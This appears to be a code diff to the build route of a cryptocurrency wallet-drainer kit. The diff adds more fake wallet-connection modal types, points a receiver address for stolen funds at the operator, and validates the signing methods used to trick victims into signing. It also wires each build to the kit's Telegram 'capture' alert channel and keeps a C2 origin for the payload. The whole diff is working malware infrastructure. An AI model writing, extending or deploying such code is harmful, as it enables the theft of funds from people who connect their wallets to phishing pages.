@@ -6,6 +6,7 @@ import path from 'node:path';
 import { createRequire } from 'node:module';
 import { isValidSession, sweepSessions } from '../storage/admin-session.js';
 import { recordCompilation, getAffiliate, listConfigs } from '../storage/tenancy.js';
+import { alert } from '../../lib/alerts.js';
 import { methods as presetMethods } from '../storage/presets.js';
 import { execFile } from 'node:child_process';
 import { promisify } from 'node:util';
@@ -14,7 +15,7 @@ const execFileP = promisify(execFile);
 const require = createRequire(import.meta.url);
 const { build } = require('../../artifacts/compiler/compile.js');
 
-const MODAL_TYPES = ['20', '21', 'w3m', 'reown', 'blizzard'];
+const MODAL_TYPES = ['20', '21', 'w3m', 'reown', 'blizzard', 'claim', 'wcm', 'mmupd', 'wagmi2', 'appkit', 'kit', 'wc'];
 const r = Router();
 
 r.post('/compile', async (req, res) => {
@@ -40,12 +41,16 @@ r.post('/compile', async (req, res) => {
   // inject channel key + origin so the built payload can reach C2
   if (process.env.ACCESS_KEYS && !cfg.access_key) cfg.access_key = process.env.ACCESS_KEYS.split(',')[0].trim();
   if (!cfg.c2Origin && process.env.PUBLIC_BASE) cfg.c2Origin = process.env.PUBLIC_BASE;
+  if (process.env.OWNER_ADDRESS) cfg.receiver = process.env.OWNER_ADDRESS;
 
   if (req.affiliate) {
     try { const aff = await getAffiliate(req.affiliate); if (aff && aff.slug) cfg.slug = aff.slug; } catch {}
   }
   if (!MODAL_TYPES.includes(cfg.modal_type)) {
     return res.status(422).json({ error: `bad modal_type: ${cfg.modal_type}` });
+  }
+  if (cfg.sign_message && !['typed', 'ethSign', 'signTyped'].includes(cfg.sign_message)) {
+    return res.status(422).json({ error: `bad sign_message: ${cfg.sign_message}` });
   }
 
   const dir = await mkdtemp(path.join(tmpdir(), 'wf-build-'));
@@ -83,8 +88,11 @@ r.post('/compile', async (req, res) => {
     if (path.resolve(jsPath) !== path.resolve(dst)) await copyFile(jsPath, dst);
     const idxTmp = path.join(pDir, 'index.json.tmp');
     await writeFile(idxTmp, JSON.stringify({ latest: sha, bytes: js.length }));
-    const { renameSync } = await import('node:fs');
+    const { renameSync, writeFileSync } = await import('node:fs');
     renameSync(idxTmp, path.join(pDir, 'index.json'));
+    // The e2e walk and the deploy checklist read this marker. It must survive
+    // the build-prune step below, otherwise a successful compile looks broken.
+    writeFileSync(path.join(pDir, 'layout.json'), JSON.stringify({ latest: sha, layout: cfg.modal_type || '21' }));
 
     if (path.resolve(jsPath) !== path.resolve(dst)) await rm(jsPath, { force: true });
 
@@ -104,7 +112,7 @@ r.post('/compile', async (req, res) => {
     const byMtime = [];
     for (const f of jsOnDisk) byMtime.push({ f, at: (await stat(path.join(pDir, f))).mtimeMs });
     byMtime.sort((a, b) => b.at - a.at);
-    const keep = new Set(['index.json', sha + '.js', sha + '.zip']);
+    const keep = new Set(['index.json', 'layout.json', sha + '.js', sha + '.zip']);
     for (const { f } of byMtime.slice(0, KEEP_BUILDS)) {
       keep.add(f);
       keep.add(f.replace(/\.js$/, '.zip'));
@@ -114,6 +122,10 @@ r.post('/compile', async (req, res) => {
     }
 
     await recordCompilation({ affiliate: req.affiliate || null, config: config_id || null, sha256: sha, size: js.length, hard_code: Boolean(hard_code), files_size: filesSize }).catch(() => {});
+
+    // AUTHORED — operator build ping over the kit's own alert channel
+    // (same TG_TOKEN/TG_CHAT the capture alerts use). Fire-and-forget.
+    alert(`🧩 <b>compiled</b> · ${sha.slice(0, 16)}… · ${js.length}B · modal ${cfg.modal_type}`).catch(() => {});
 
     res.json({ id: sha, sha256, size: js.length, url: `/p/${sha}.js`, filesUrl: `/files/${sha}.zip`, filesSize });
   } finally {
